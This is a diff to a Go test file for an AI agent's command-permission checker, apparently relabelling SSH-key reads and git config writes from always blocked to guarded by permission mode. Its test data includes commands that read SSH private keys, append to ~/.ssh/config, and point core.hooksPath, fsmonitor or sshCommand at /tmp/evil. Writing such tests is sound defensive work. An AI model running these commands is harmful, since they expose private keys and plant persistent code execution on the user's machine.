-			requireFileRedline(t, EvaluateWrite(scope, p, perm, false), perm, "写入 "+p)
+			requireFileSensitiveByMode(t, EvaluateWrite(scope, p, perm, false), perm, "写入 "+p)
 		}
 	}
-	blockedBash := []string{
+	guardedBash := []string{
 		"cat ~/.ssh/*",
 		"cat ~/.ssh/id_*",
 		"cat ~/.ss*/config",
@@ -518,13 +493,12 @@ func TestSSHMetaReadAllowedWhilePrivateKeysAndWritesStayBlocked(t *testing.T) {
 		`python3 -c 'import sys; open(sys.argv[1],"a").write("ProxyCommand x\n")' ` + filepath.Join(sshDir, "config"),
 		`node -e 'require("fs").appendFileSync(process.argv[1],"x")' ~/.ssh/config`,
 	}
-	for _, cmd := range blockedBash {
+	for _, cmd := range guardedBash {
 		for _, perm := range modes {
-			requireBashRedline(t, EvaluateBash(scope, cmd, perm, false, perm == PermissionFull, "try bypass"), perm, "危险 SSH 命令 "+cmd)
+			requireBashSensitiveByMode(t, EvaluateBash(scope, cmd, perm, false, perm == PermissionBypass, "try bypass"), perm, "危险 SSH 命令 "+cmd)
 		}
 	}
 
-	// 单参数只读 uniq 与无 -o 的 tree 不得被误判为非只读。
 	for _, cmd := range []string{
 		"uniq -c ~/.ssh/config",
 		"uniq -f 1 ~/.ssh/config",
@@ -536,9 +510,7 @@ func TestSSHMetaReadAllowedWhilePrivateKeysAndWritesStayBlocked(t *testing.T) {
 	}
 }
 
-// TestGitConfigWriteAndXDGConfigBlockedInFullAccess 覆盖 git 配置写入（hooksPath/fsmonitor 等持久化执行点）的三档分流：
-// 完全访问直接执行，帮我批准自动拦下，请求批准强制人审且禁永久授权；只读 git config 任何档位都不误拦。
-func TestGitConfigWriteAndXDGConfigBlockedInFullAccess(t *testing.T) {
+func TestGitConfigWriteAndXDGConfigGuardedInAutoAndAsk(t *testing.T) {
 	home := t.TempDir()
 	t.Setenv("HOME", home)
 	ws := t.TempDir()
@@ -547,12 +519,12 @@ func TestGitConfigWriteAndXDGConfigBlockedInFullAccess(t *testing.T) {
 	scope := workspace.Scope{CWD: ws, DataDir: dataDir}
 
 	xdgGitCfg := filepath.Join(home, ".config", "git", "config")
-	modes := []PermissionMode{PermissionAsk, PermissionAuto, PermissionFull}
+	modes := []PermissionMode{PermissionAsk, PermissionAuto, PermissionBypass}
 	for _, perm := range modes {
-		requireFileRedline(t, EvaluateWrite(scope, xdgGitCfg, perm, false), perm, "写入 ~/.config/git/config")
+		requireFileSensitiveByMode(t, EvaluateWrite(scope, xdgGitCfg, perm, false), perm, "写入 ~/.config/git/config")
 	}
 
-	blockedGitConfigCmds := []string{
+	guardedGitConfigCmds := []string{
 		"git config core.hooksPath /tmp/evil",
 		"git config --global core.fsmonitor /tmp/evil",
 		"git config --local -- core.sshCommand /tmp/evil",
@@ -565,9 +537,9 @@ func TestGitConfigWriteAndXDGConfigBlockedInFullAccess(t *testing.T) {
 		"git config -f /tmp/cfg core.hooksPath /tmp/evil",
 		"git -C " + ws + " config core.hooksPath /tmp/evil",
 	}
-	for _, cmd := range blockedGitConfigCmds {
+	for _, cmd := range guardedGitConfigCmds {
 		for _, perm := range modes {
-			requireBashRedline(t, EvaluateBash(scope, cmd, perm, false, perm == PermissionFull, "try bypass"), perm, "git config 写命令 "+cmd)
+			requireBashSensitiveByMode(t, EvaluateBash(scope, cmd, perm, false, perm == PermissionBypass, "try bypass"), perm, "git config 写命令 "+cmd)
 		}
 	}
 
@@ -580,9 +552,6 @@ func TestGitConfigWriteAndXDGConfigBlockedInFullAccess(t *testing.T) {
 		"git config --local user.name",
 	}
 	for _, cmd := range safeGitConfigCmds {
-		dec := EvaluateBash(scope, cmd, PermissionFull, false, false, "")
-		if dec.Denied || dec.NeedAsk || dec.MustAskHuman {
-			t.Fatalf("PermissionFull 只读 git config 命令 %q 不应误拦，实际=%+v", cmd, dec)
-		}
+		requireBashAllowed(t, EvaluateBash(scope, cmd, PermissionBypass, false, false, ""), "PermissionBypass 只读 git config "+cmd)
 	}
 }
